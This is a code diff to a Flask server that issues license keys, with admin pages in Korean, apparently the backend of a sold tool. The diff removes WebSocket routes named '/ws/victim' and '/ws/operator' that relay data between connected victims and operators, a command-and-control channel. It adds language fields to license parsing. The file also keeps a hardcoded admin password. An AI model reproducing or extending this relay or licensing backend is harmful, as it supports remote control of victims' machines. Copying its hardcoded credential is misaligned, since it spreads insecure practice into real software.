@@ -1,17 +1,11 @@
-from flask import Flask, request, jsonify, render_template_string, send_from_directory
-from flask_sock import Sock
+from flask import Flask, request, jsonify, render_template_string
 import sqlite3
 import os
 import secrets
-import threading
 
 app = Flask(__name__)
-sock = Sock(app)
 DB_FILE = "licenses.db"
 ADMIN_PASS = "adadmin!"
-
-victims = {}
-operators = set()
 
 def init_db():
     conn = sqlite3.connect(DB_FILE)
@@ -32,10 +26,13 @@ def init_db():
     if os.path.exists("licenses.txt"):
         with open("licenses.txt", "r", encoding="utf-8") as f:
             for line in f:
-                key = line.strip()
-                if key:
+                line = line.strip()
+                if line:
+                    parts = line.split(',')
+                    key = parts[0].strip()
+                    lang = parts[1].strip() if len(parts) > 1 else 'ko'
                     try:
-                        conn.execute("INSERT OR IGNORE INTO licenses (key) VALUES (?)", (key,))
+                        conn.execute("INSERT OR REPLACE INTO licenses (key, lang) VALUES (?, ?)", (key, lang))
                     except:
                         pass
                         
@@ -85,7 +82,7 @@ def admin():
             try:
                 conn.execute("INSERT INTO licenses (key, lang) VALUES (?, ?)", (new_key, lang))
                 conn.commit()
-                return f"<h1>생성됨: {new_key} (언어: {lang})</h1><a href='/admin'>뒤로</a>"
+                return f"<h1>생성됨: {new_key} (언어: {lang})</h1><p>licenses.txt 추가 형식: <b>{new_key},{lang}</b></p><a href='/admin'>뒤로</a>"
             except sqlite3.IntegrityError:
                 return "<h1>키 중복!</h1><a href='/admin'>뒤로</a>"
             finally:
@@ -104,39 +101,6 @@ def admin():
         <button type="submit">키 생성</button>
     </form>
     '''
-
-@sock.route('/ws/victim')
-def ws_victim(ws):
-    victim_id = id(ws)
-    print(f"[+] Victim connected: {victim_id}")
-    victims[victim_id] = ws
-    try:
-        while True:
-            data = ws.receive()
-            if data:
-                for op in list(operators):
-                    try: op.send(data)
-                    except: pass
-    except Exception as e:
-        print(f"[-] Victim disconnected: {victim_id} ({e})")
-    finally:
-        if victim_id in victims: del victims[victim_id]
-
-@sock.route('/ws/operator')
-def ws_operator(ws):
-    print("[+] Operator connected")
-    operators.add(ws)
-    try:
-        while True:
-            data = ws.receive()
-            if data:
-                for v in list(victims.values()):
-                    try: v.send(data)
-                    except: pass
-    except Exception as e:
-        print(f"[-] Operator disconnected: {e}")
-    finally:
-        if ws in operators: operators.remove(ws)
 
 if __name__ == '__main__':
     app.run(host='0.0.0.0', port=5000)
